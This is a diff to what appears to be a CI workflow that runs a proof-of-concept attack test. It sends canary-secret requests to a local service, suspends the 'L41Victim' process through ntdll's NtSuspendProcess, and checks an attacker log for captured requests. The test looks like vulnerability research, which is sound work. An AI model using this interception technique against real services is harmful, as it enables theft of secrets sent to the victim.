@@ -46,13 +46,41 @@ jobs:
           Write-Host '--- raw attacker log (pre-requests) ---'
           Get-Content $pub -ErrorAction SilentlyContinue
           if ((Get-Content $pub -ErrorAction SilentlyContinue) -match 'HTTP_CREATE_OK') {
-            Write-Host '--- sending canary requests ---'
+            Write-Host '--- phase A: normal load race (200 requests) ---'
             $ok=0; $fail=0
-            for ($i=0; $i -lt 20; $i++) {
-              try { $null = Invoke-WebRequest -UseBasicParsing -Uri 'http://localhost:5141/secret' -Headers @{'X-L41-CANARY'='L41SECRET123'} -TimeoutSec 3; $ok++ } catch { $fail++ }
+            for ($i=0; $i -lt 200; $i++) {
+              try { $null = Invoke-WebRequest -UseBasicParsing -Uri 'http://localhost:5141/secret' -Headers @{'X-L41-CANARY'='L41SECRET123'} -TimeoutSec 2; $ok++ } catch { $fail++ }
             }
-            Write-Host "REQ_OK=$ok REQ_FAIL=$fail"
-            Start-Sleep -Seconds 5
+            Write-Host "PHASEA_OK=$ok PHASEA_FAIL=$fail"
+            Start-Sleep -Seconds 2
+            $logA = Get-Content $pub -ErrorAction SilentlyContinue
+            Write-Host "PHASEA_CAPTURED=" + (($logA | Select-String -Pattern 'RAW_RECEIVED|CAPTURED_MARKER').Count)
+            Write-Host '--- phase B: suspend victim, then send canary request ---'
+            Add-Type @"
+using System;
+using System.Runtime.InteropServices;
+public static class NT {
+  [DllImport("ntdll.dll")] public static extern int NtSuspendProcess(IntPtr h);
+  [DllImport("ntdll.dll")] public static extern int NtResumeProcess(IntPtr h);
+  [DllImport("kernel32.dll")] public static extern IntPtr OpenProcess(uint access, bool inherit, int pid);
+}
+"@
+            $victimProc = Get-CimInstance Win32_Process -Filter "Name='dotnet.exe'" | Where-Object { $_.CommandLine -like '*L41Victim.dll*' } | Select-Object -First 1
+            $h = [IntPtr]::Zero
+            if ($victimProc) {
+              Write-Host "VICTIM_PID=$($victimProc.ProcessId)"
+              $h = [NT]::OpenProcess(0x0800, $false, $victimProc.ProcessId)
+              Write-Host "SUSPEND_RC=$([NT]::NtSuspendProcess($h))"
+            }
+            Start-Sleep -Seconds 2
+            $canaryOk=0; $canaryFail=0
+            for ($i=0; $i -lt 3; $i++) {
+              try { $null = Invoke-WebRequest -UseBasicParsing -Uri 'http://localhost:5141/secret' -Headers @{'X-L41-CANARY'='L41SECRET123'} -TimeoutSec 3; $canaryOk++ } catch { $canaryFail++ }
+            }
+            Write-Host "CANARY_OK=$canaryOk CANARY_FAIL=$canaryFail"
+            Start-Sleep -Seconds 3
+            if ($h -ne [IntPtr]::Zero) { Write-Host "RESUME_RC=$([NT]::NtResumeProcess($h))" }
+            Start-Sleep -Seconds 3
           }
           Write-Host '--- raw attacker log (post-requests) ---'
           Get-Content $pub -ErrorAction SilentlyContinue
